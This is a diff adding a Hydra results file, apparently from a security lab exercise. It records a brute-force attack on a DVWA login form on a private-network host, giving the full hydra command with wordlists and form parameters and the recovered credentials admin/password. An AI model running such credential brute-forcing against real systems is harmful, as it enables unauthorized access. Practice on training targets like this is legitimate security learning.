@@ -1,0 +1,2 @@
+# Hydra v9.7 run at 2026-11-27 19:17:47 on 192.168.56.102 http-post-form (hydra -L /home/lorenzo/auditoria-segurança/wordlists/user.txt -P /home/lorenzo/auditoria-segurança/wordlists/pass.txt -o /home/lorenzo/auditoria-segurança/results/hydra_dwa.txt 192.168.56.102 http-post-form /dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed)
+[80][http-post-form] host: 192.168.56.102   login: admin   password: password
